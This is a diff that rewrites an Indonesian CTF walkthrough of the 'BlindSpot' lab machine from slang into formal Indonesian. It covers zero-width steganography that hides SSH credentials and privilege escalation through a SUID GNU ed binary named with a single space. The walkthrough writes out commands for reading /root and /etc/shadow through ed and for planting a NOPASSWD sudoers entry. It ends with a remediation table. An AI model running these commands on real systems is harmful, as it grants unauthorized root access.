@@ -9,9 +9,9 @@
 | Kerentanan | SUID `ed` di `/usr/bin/ ` (CWE-269, CWE-732), tanpa CVE |
 | Tanggal | 2026-12-01 |
 
-Port 80 ngasih halaman 616 byte, tapi teks yang kelihatan cuma 16 byte. Sisa 200 karakter itu zero-width, dan kalau di-decode hasilnya `flag{1nv151b13:invisible}`. Pecah di titik dua, jadi deh kredensial SSH: user `1nv151b13`, password `invisible`. Flag user ada di `~/user.txt`. Buat root, `find / -perm -4000` nampilin file yang namanya cuma satu spasi. Itu GNU `ed` dengan bit SUID, dan `ed` tetap jalan sebagai root buat urusan file walaupun turun jadi user biasa pas bikin shell `!sh`. Satu perintah `p` cukup buat baca `/root/root.txt`.
+Di port 80 ada halaman berukuran 616 byte, padahal teks yang benar-benar terlihat hanya 16 byte. Sisa 200 karakter di halaman itu berupa karakter zero-width yang tidak menampilkan apa pun di layar. Kalau rangkaian karakter tersebut di-decode, hasilnya adalah string `flag{1nv151b13:invisible}`. Titik dua di tengahnya memisahkan kredensial SSH: user `1nv151b13` dan password `invisible`. Flag user ada di `~/user.txt`. Untuk naik ke root, `find / -perm -4000` menampilkan sebuah file yang namanya hanya satu spasi. File itu ternyata GNU `ed` yang dipasangi bit SUID. `ed` tetap berjalan sebagai root saat membuka dan menulis file, walaupun dia menurunkan privilege sebelum menjalankan shell lewat `!sh`. Cukup satu perintah `p` untuk membaca `/root/root.txt`.
 
-Mesin ini gak punya CVE. Dua-duanya kesalahan konfigurasi: secret yang dikirim di body HTTP, dan bit SUID yang ketinggalan di text editor.
+Mesin ini tidak punya CVE. Kedua celahnya murni kesalahan konfigurasi: secret yang dikirim di body HTTP, dan bit SUID yang lupa dicabut dari sebuah text editor.
 
 ```mermaid
 flowchart LR
@@ -23,7 +23,7 @@ flowchart LR
 
 ## 1. Recon
 
-Perintah pertama itu scan TCP penuh, soalnya nebak-nebak "pasti cuma 22 dan 80" itu cara paling gampang buat kelewat port:
+Perintah pertama adalah scan TCP penuh. Menebak bahwa port yang terbuka hanya 22 dan 80 justru cara paling mudah untuk melewatkan port lain:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -33,13 +33,13 @@ PORT   STATE SERVICE VERSION
 80/tcp open  http    Werkzeug/3.1.8 Python/3.14.3
 ```
 
-Tiap flag ada gunanya. `-p-` scan semua 65535 port, `--open` nyembunyiin port tertutup biar daftarnya kebaca, `--min-rate 3000` biar cepat, dan `-Pn` matiin host discovery. Yang terakhir itu penting kalau nyerang dari Windows: nmap bakal bilang "host seems down" padahal `ping` dibales, dan tanpa `-Pn` hasilnya kosong. `-sT` dipakai karena Windows gak bisa SYN scan tanpa admin; di Kali, `sudo nmap -sS -Pn -p- --min-rate 3000 192.168.1.14` ngasih hasil sama tapi lebih cepat.
+Setiap flag punya fungsi sendiri. `-p-` memindai seluruh 65535 port, `--open` menyembunyikan port tertutup supaya daftarnya tetap mudah dibaca, `--min-rate 3000` mempercepat scan, dan `-Pn` mematikan host discovery. Flag terakhir penting kalau kamu menyerang dari Windows: nmap akan melaporkan "host seems down" padahal `ping` dijawab, dan tanpa `-Pn` hasil scan-nya kosong. `-sT` dipakai karena Windows tidak bisa melakukan SYN scan tanpa hak admin. Di Kali, `sudo nmap -sS -Pn -p- --min-rate 3000 192.168.1.14` memberi hasil yang sama tetapi lebih cepat.
 
-Cuma dua port yang jawab. 22 butuh kredensial yang belum kita punya, jadi web jadi pintu masuk. Versinya `Werkzeug/3.1.8`, itu server development Flask. App Flask kecil biasanya cuma punya satu dua route, jadi halaman itu sendiri lebih menarik daripada langsung brute force direktori.
+Hanya dua port yang menjawab. Port 22 membutuhkan kredensial yang belum kita miliki, jadi web menjadi pintu masuk. Versi servernya `Werkzeug/3.1.8`, yaitu server development bawaan Flask. Aplikasi Flask kecil biasanya hanya punya satu atau dua route, jadi halamannya sendiri lebih menarik untuk diperiksa daripada langsung brute force direktori.
 
-## 2. Flag yang gak kelihatan
+## 2. Flag yang tidak terlihat
 
-Mulai dari apa yang dikasih halaman. `-s` ngeheningin progress meter curl, dan `head -c 60` motong setelah 60 byte biar terminal gak penuh karakter aneh:
+Mulai dari apa yang ditampilkan halaman. Flag `-s` mematikan progress meter curl, dan `head -c 60` memotong output setelah 60 byte supaya terminal tidak dipenuhi karakter aneh:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -47,9 +47,9 @@ Mulai dari apa yang dikasih halaman. `-s` ngeheningin progress meter curl, dan `
 Flag is not here
 ```
 
-<img src="web-zero-width.png" alt="Browser di 192.168.1.14 yang cuma menampilkan teks Flag is not here" width="100%">
+<img src="web-zero-width.png" alt="Browser di 192.168.1.14 yang hanya menampilkan teks Flag is not here" width="100%">
 
-Teks yang kelihatan cuma 16 byte. Sekarang hitung yang beneran dikirim server:
+Teks yang terlihat hanya 16 byte. Sekarang kita hitung berapa byte yang sebenarnya dikirim server:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -57,7 +57,7 @@ Teks yang kelihatan cuma 16 byte. Sekarang hitung yang beneran dikirim server:
 616
 ```
 
-616 lawan 16, selisihnya 600 byte. Biar yakin selisih itu bukan markup, bandingin sama path yang gak ada, lalu lihat header-nya:
+616 dibanding 16, selisihnya 600 byte. Untuk memastikan selisih itu bukan sekadar markup, kita bandingkan dengan path yang tidak ada, lalu periksa header-nya:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -73,9 +73,9 @@ Content-Length: 616
 Connection: close
 ```
 
-`-D -` nulis header ke stdout dan `-o /dev/null` buang body-nya, jadi yang tampil cuma header. Kalau jalan dari Windows, ganti jadi `-o NUL`; curl.exe nganggep `/dev/null` sebagai `D:\dev\null` dan gagal dengan write error.
+`-D -` menulis header ke stdout dan `-o /dev/null` membuang body, jadi yang tampil hanya header. Kalau dijalankan dari Windows, ganti menjadi `-o NUL`; curl.exe membaca `/dev/null` sebagai `D:\dev\null` dan gagal dengan write error.
 
-Halaman 404 cuma 207 byte, jadi "not found" biasa gak mungkin nyampe 616. Kelebihan byte di `/` itu karakter yang makan tempat tapi gak kelihatan: `U+200B` (zero width space) buat bit 0, `U+200D` (zero width joiner) buat bit 1, dan 200 karakter makan 600 byte di UTF-8. Itu 25 byte teks tersembunyi, jadi ini steganografi, bukan enkripsi. Gak butuh key, satu loop sudah cukup:
+Halaman 404 hanya 207 byte, jadi halaman "not found" biasa tidak mungkin mencapai 616 byte. Kelebihan byte di `/` berasal dari karakter yang memakan tempat tetapi tidak terlihat: `U+200B` (zero width space) mewakili bit 0, `U+200D` (zero width joiner) mewakili bit 1, dan 200 karakter menghabiskan 600 byte dalam UTF-8. Jumlah itu setara 25 byte teks tersembunyi, jadi ini steganografi, bukan enkripsi. Tidak perlu key, satu loop sudah cukup:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -83,9 +83,9 @@ Halaman 404 cuma 207 byte, jadi "not found" biasa gak mungkin nyampe 616. Kelebi
 flag{1nv151b13:invisible}
 ```
 
-Python-nya baca seluruh body, simpan dua karakter zero-width itu aja, ubah `U+200D` jadi 1 dan `U+200B` jadi 0, potong string bit tiap delapan, lalu cetak tiap potongan sebagai karakter.
+Skrip Python itu membaca seluruh body, menyimpan hanya dua karakter zero-width tadi, mengubah `U+200D` menjadi 1 dan `U+200B` menjadi 0, memotong string bit setiap delapan karakter, lalu mencetak setiap potongan sebagai satu karakter.
 
-String ini petunjuk, bukan target: titik duanya mecah jadi user `1nv151b13` dan password `invisible`. File flag aslinya nyetak `--- Objective Secured ---`.
+String ini adalah petunjuk, bukan flag target. Titik duanya memisahkan string menjadi user `1nv151b13` dan password `invisible`. File flag yang asli hanya mencetak `--- Objective Secured ---`.
 
 ## 3. SSH sebagai 1nv151b13
 
@@ -104,11 +104,11 @@ uid=1000(1nv151b13) gid=1000(1nv151b13) groups=1000(1nv151b13)
 --- Objective Secured ---
 ```
 
-`id` nunjukin cuma satu grup dan gak ada grup sudo, jadi jalur cepat itu ketutup sebelum dicoba. `user.txt` punya root tapi bisa dibaca grup `1nv151b13`, jadi akun dari petunjuk web bisa ambil flag user tanpa privesc.
+`id` menunjukkan hanya ada satu grup dan tidak ada grup sudo, jadi jalur cepat itu tertutup bahkan sebelum dicoba. `user.txt` dimiliki root tetapi bisa dibaca grup `1nv151b13`, jadi akun dari petunjuk web bisa mengambil flag user tanpa perlu privesc.
 
 ## 4. Enumerasi lokal
 
-Cek paling murah dulu: apa akun ini boleh pinjam root?
+Kita mulai dari pengecekan yang paling murah: apakah akun ini boleh meminjam hak root?
 
 ```bash
 1nv151b13@BlindSpot:~$ echo invisible | sudo -S -l
@@ -118,7 +118,7 @@ Cek paling murah dulu: apa akun ini boleh pinjam root?
 Linux BlindSpot 7.0.8-0-stable #1-Alpine SMP PREEMPT_DYNAMIC 2026-05-16 x86_64 Linux
 ```
 
-Alpine, dan `sudo` nolak akun ini walaupun passwordnya dikasih. Berikutnya file yang bisa kita tulis dan binary yang bawa privilege. Ada tiga kandidat, dan ketiganya mentok:
+Sistemnya Alpine, dan `sudo` tetap menolak akun ini walaupun passwordnya sudah diberikan. Langkah berikutnya adalah memeriksa file yang bisa kita tulis dan binary yang membawa privilege. Ada tiga kandidat, dan ketiganya buntu:
 
 ```bash
 1nv151b13@BlindSpot:~$ ls -la /opt
@@ -128,7 +128,7 @@ Alpine, dan `sudo` nolak akun ini walaupun passwordnya dikasih. Berikutnya file 
 command_user="1nv151b13:1nv151b13"
 ```
 
-`/opt/app.py` bisa ditulis siapa saja, tapi service OpenRC jalanin itu sebagai `1nv151b13`. Ngedit app-nya cuma ngasih eksekusi kode sebagai user yang emang udah kita punya, jadi bukan privesc.
+`/opt/app.py` bisa ditulis siapa saja, tetapi service OpenRC menjalankannya sebagai `1nv151b13`. Mengedit aplikasi itu hanya memberi eksekusi kode sebagai user yang sudah kita miliki, jadi bukan privesc.
 
 ```bash
 1nv151b13@BlindSpot:~$ ls -la /bin/bbsuid
@@ -138,18 +138,18 @@ command_user="1nv151b13:1nv151b13"
 bbsuid: Only root can install symlinks
 ```
 
-`bbsuid` SUID root dan gak bisa dibaca, jadi kelihatan menjanjikan. Ternyata dia ngecek real uid, bukan effective uid, dan real uid kita tetap user biasa, jadi ditolak.
+`bbsuid` berjalan sebagai SUID root dan tidak bisa dibaca, jadi sekilas terlihat menjanjikan. Ternyata program itu memeriksa real uid, bukan effective uid. Real uid kita tetap user biasa, jadi percobaannya ditolak.
 
 ```bash
 1nv151b13@BlindSpot:~$ getcap -r / 2>/dev/null
 /usr/bin/python3.14 cap_net_bind_service=ep
 ```
 
-`getcap` cuma nemu satu capability, dan itu cuma izin bind port di bawah 1024, yang toh udah dipakai app-nya.
+`getcap` hanya menemukan satu capability, dan itu pun hanya izin untuk bind port di bawah 1024, yang sudah dipakai aplikasinya.
 
 ## 5. SUID ed yang namanya spasi
 
-Karena sudo, service yang bisa ditulis, dan capability udah ketutup, langkah berikutnya daftar setuid:
+Karena sudo, service yang bisa ditulis, dan capability semuanya sudah tertutup, langkah berikutnya adalah memeriksa daftar setuid:
 
 ```bash
 1nv151b13@BlindSpot:~$ find / -xdev -perm -4000 -type f 2>/dev/null
@@ -166,9 +166,9 @@ Karena sudo, service yang bisa ditulis, dan capability udah ketutup, langkah ber
 /usr/bin/chfn
 ```
 
-`-perm -4000` nyari bit setuid, `-type f` ngelewatin direktori, `-xdev` tetap di filesystem root, dan `2>/dev/null` nyembunyiin error izin dari direktori yang gak bisa dibaca. Sebagian besar daftar itu bawaan Alpine: `mount`, `umount`, `passwd`, `sudo`, dan kawan-kawannya memang SUID sejak awal.
+`-perm -4000` mencari bit setuid, `-type f` melewati direktori, `-xdev` tetap berada di filesystem root, dan `2>/dev/null` menyembunyikan error izin dari direktori yang tidak bisa dibaca. Sebagian besar daftar itu bawaan Alpine: `mount`, `umount`, `passwd`, `sudo`, dan kawan-kawannya memang sudah SUID sejak awal.
 
-Yang harus dihentikan cuma baris `/usr/bin/`. `find` nyetak path sebagai direktori plus nama, dan nama file ini satu spasi, jadi path-nya berhenti di spasi yang gak kelihatan. Cetak pakai escape biar kelihatan:
+Yang perlu diperhatikan hanya baris `/usr/bin/`. `find` mencetak path sebagai direktori ditambah nama file, dan nama file ini hanya satu spasi, jadi path-nya terlihat berhenti di spasi yang tidak kelihatan. Cetak ulang dengan escape supaya namanya muncul:
 
 ```bash
 1nv151b13@BlindSpot:~$ find / -xdev -perm -4000 -type f -print0 2>/dev/null | xargs -0 -n1 printf '%q\n' | grep 'usr/bin'
@@ -177,16 +177,16 @@ Yang harus dihentikan cuma baris `/usr/bin/`. `find` nyetak path sebagai direkto
 ...
 ```
 
-`-print0` misahin hasil pakai byte NUL, bukan newline, `xargs -0` baca pemisah itu, dan `printf '%q'` nyetak nama dalam bentuk shell-quoted. Spasinya muncul sebagai `\ `.
+`-print0` memisahkan hasil dengan byte NUL, bukan newline, `xargs -0` membaca pemisah tersebut, dan `printf '%q'` mencetak nama dalam bentuk shell-quoted. Spasi di nama file muncul sebagai `\ `.
 
-Hasil escape cuma buktiin entri spasi itu ada. Python bisa daftar isi direktori dan nunjukin semua nama aneh sekaligus:
+Hasil escape tadi hanya membuktikan bahwa entri bernama spasi itu ada. Python bisa mendaftar isi direktori sekaligus menampilkan semua nama aneh:
 
 ```bash
 1nv151b13@BlindSpot:~$ /usr/bin/python3 -c "import os;print([(repr(n),oct(os.stat('/usr/bin/'+n).st_mode)) for n in os.listdir('/usr/bin') if n.strip()=='' or any(ord(x)>126 for x in n)])"
 [("' '", '0o104755'), ("' \\u2063'", '0o100755')]
 ```
 
-Dua nama aneh, dua mode beda. Yang isinya spasi murni `4755`, SUID dan milik root. Yang kedua spasi plus invisible separator, `0755`, dan gak ngasih apa-apa. Decoy itulah alasan cek mode dulu sebelum jalanin apa pun. Bungkus path-nya pakai kutip tunggal biar spasinya dipertahankan shell:
+Ada dua nama aneh dengan mode yang berbeda. Yang isinya spasi murni bermode `4755`, SUID dan milik root. Yang kedua adalah spasi plus invisible separator dengan mode `0755`, dan tidak memberi keuntungan apa pun. Decoy itulah alasan kita memeriksa mode dulu sebelum menjalankan apa pun. Bungkus path-nya dengan kutip tunggal supaya spasinya tidak dibuang shell:
 
 ```bash
 1nv151b13@BlindSpot:~$ stat '/usr/bin/ '
@@ -196,7 +196,7 @@ Access: (4755/-rwsr-xr-x)  Uid: (    0/root)  Gid: (    0/root)
 ...
 ```
 
-Berikutnya kenali binary-nya. File-nya bisa dibaca, jadi `strings` jalan:
+Setelah itu kenali binary-nya. File-nya bisa dibaca, jadi `strings` bisa dipakai:
 
 ```bash
 1nv151b13@BlindSpot:~$ strings '/usr/bin/ ' | grep -iE 'usage|ed is'
@@ -204,16 +204,16 @@ Usage: %s [options] [[+line] file]
 Ed is the standard text editor.
 ```
 
-Itu GNU `ed`, line editor. Editor itu kombinasi buruk buat SUID, karena kerjaannya ya buka dan tulis file.
+Ternyata itu GNU `ed`, sebuah line editor. Editor adalah kombinasi yang buruk untuk SUID, karena pekerjaan utamanya memang membuka dan menulis file.
 
-Jalan yang paling keliatan itu shell escape, jadi coba itu dulu. `printf` ngirim dua perintah lewat pipe: `!id` jalanin perintah shell dari dalam `ed`, dan `q` keluar:
+Jalan yang paling terlihat adalah shell escape, jadi kita coba itu dulu. `printf` mengirim dua perintah lewat pipe: `!id` menjalankan perintah shell dari dalam `ed`, dan `q` keluar:
 
 ```bash
 1nv151b13@BlindSpot:~$ printf '!id\nq\n' | '/usr/bin/ ' 2>&1
 uid=1000(1nv151b13) gid=1000(1nv151b13) groups=1000(1nv151b13)
 ```
 
-Hasilnya `uid=1000`, jadi `ed` nurunin effective uid sebelum bikin shell. Di build ini shell escape mentok. Operasi file beda jalur, dan di situ effective uid tetap 0:
+Hasilnya `uid=1000`, artinya `ed` menurunkan effective uid sebelum membuat shell. Di build ini, shell escape memang buntu. Operasi file memakai jalur yang berbeda, dan di jalur itu effective uid tetap 0:
 
 ```bash
 1nv151b13@BlindSpot:~$ printf 'p\nq\n' | '/usr/bin/ ' /root/root.txt
@@ -221,9 +221,9 @@ Hasilnya `uid=1000`, jadi `ed` nurunin effective uid sebelum bikin shell. Di bui
 --- Objective Secured ---
 ```
 
-`ed file` nyetak jumlah byte saat buka file, itu angka `44`, dan `p` nyetak baris sekarang. Bacaan itu flag root. Trik sama berlaku buat `/etc/shadow`, karena `ed` buka file-nya sebagai root.
+`ed file` mencetak jumlah byte saat membuka file, yaitu angka `44`, lalu `p` mencetak baris saat ini. Hasil bacaan itulah flag root. Trik yang sama berlaku untuk `/etc/shadow`, karena `ed` membuka file tersebut sebagai root.
 
-Nulis juga pakai jalur yang sama. Di `ed`, `a` mulai nambah baris, teksnya menyusul, satu titik `.` nutup input, `w` nulis, dan `q` keluar. `/etc/sudoers` nge-include `/etc/sudoers.d`, jadi satu file di sana cukup:
+Menulis juga memakai jalur yang sama. Di `ed`, `a` mulai menambah baris, teksnya menyusul, satu titik `.` menutup input, `w` menulis, dan `q` keluar. `/etc/sudoers` meng-include `/etc/sudoers.d`, jadi satu file di direktori itu sudah cukup:
 
 ```bash
 1nv151b13@BlindSpot:~$ printf 'a\n1nv151b13 ALL=(ALL) NOPASSWD: ALL\n.\nw\nq\n' | '/usr/bin/ ' /etc/sudoers.d/99-pwn
@@ -231,24 +231,24 @@ Nulis juga pakai jalur yang sama. Di `ed`, `a` mulai nambah baris, teksnya menyu
 uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)
 ```
 
-`sudo -S` baca password dari standard input, itu sebabnya password-nya dikirim lewat pipe, bukan diketik di prompt. Hapus `/etc/sudoers.d/99-pwn` setelah selesai biar mesinnya balik ke kondisi awal.
+`sudo -S` membaca password dari standard input, itu sebabnya password dikirim lewat pipe, bukan diketik di prompt. Hapus `/etc/sudoers.d/99-pwn` setelah selesai supaya mesin kembali ke kondisi awal.
 
 ## 6. Flags
 
 | Flag | Path | Catatan |
 | --- | --- | --- |
-| User | `/home/1nv151b13/user.txt` | `-rw-r----- root 1nv151b13`, jadi kredensial web udah cukup buat baca |
-| Root | `/root/root.txt` | cuma root, dibaca lewat SUID `ed` |
+| User | `/home/1nv151b13/user.txt` | `-rw-r----- root 1nv151b13`, jadi kredensial web sudah cukup untuk membacanya |
+| Root | `/root/root.txt` | hanya root yang bisa membacanya, diambil lewat SUID `ed` |
 
 ## 7. Apa yang salah, dan cara memperbaikinya
 
 | # | Temuan | Dampak | Perbaikan |
 | --- | --- | --- | --- |
-| 1 | Data autentikasi disembunyiin di body pakai karakter zero-width | Siapa pun yang punya `curl` dan decoder lima baris dapet password SSH | Steganografi bukan kontrol akses. Jangan pernah taruh kredensial atau flag di body respons |
-| 2 | GNU `ed` disalin ke `/usr/bin/ ` dengan mode `4755` | Read dan write sebagai root, termasuk `/etc/shadow` dan `/etc/sudoers.d` | `chmod u-s` binary-nya. Editor gak pernah butuh SUID |
-| 3 | Audit SUID ngelewatin copy yang namanya spasi | Namanya ilang di output `ls` dan di baris `find` biasa | Audit pakai `find -print0` plus `printf '%q'`, dan bandingin sama database paket |
-| 4 | String yang sama jadi flag web sekaligus password SSH | Satu langkah decode langsung ngasih akun valid | Pisahin secret per layanan, dan rotasi |
-| 5 | `/opt/app.py` mode `0777` dan dijalanin service | Siapa pun yang udah masuk box bisa ngubah isi halaman | `chmod 644` dan biarin app-nya milik root |
-| 6 | `/bin/bbsuid` dikirim sebagai binary SUID mode `0111` dengan installer khusus root | Nambah bagian yang bisa diserang tanpa perlu | Hapus helper SUID bikinan sendiri, atau biarin readable dan diaudit |
+| 1 | Data autentikasi disembunyikan di body memakai karakter zero-width | Siapa pun yang punya `curl` dan decoder lima baris mendapatkan password SSH | Steganografi bukan kontrol akses. Jangan pernah menaruh kredensial atau flag di body respons |
+| 2 | GNU `ed` disalin ke `/usr/bin/ ` dengan mode `4755` | Read dan write sebagai root, termasuk `/etc/shadow` dan `/etc/sudoers.d` | `chmod u-s` binary-nya. Editor tidak pernah butuh SUID |
+| 3 | Audit SUID melewatkan copy yang namanya spasi | Namanya hilang di output `ls` dan di baris `find` biasa | Audit memakai `find -print0` plus `printf '%q'`, dan bandingkan dengan database paket |
+| 4 | String yang sama menjadi flag web sekaligus password SSH | Satu langkah decode langsung memberi akun valid | Pisahkan secret per layanan, dan rotasi |
+| 5 | `/opt/app.py` bermode `0777` dan dijalankan service | Siapa pun yang sudah masuk box bisa mengubah isi halaman | `chmod 644` dan biarkan app-nya milik root |
+| 6 | `/bin/bbsuid` dikirim sebagai binary SUID mode `0111` dengan installer khusus root | Menambah bagian yang bisa diserang tanpa perlu | Hapus helper SUID buatan sendiri, atau biarkan readable dan diaudit |
 
-Dua kesalahan kecil yang bikin mesin ini bisa diambil alih: secret yang dikirim di body HTTP, dan bit SUID yang ketinggalan di text editor yang namanya cuma spasi.
+Jadi ada dua kesalahan kecil yang membuat mesin ini bisa diambil alih: secret yang dikirim di body HTTP, dan bit SUID yang lupa dicabut dari sebuah text editor yang namanya hanya satu spasi.
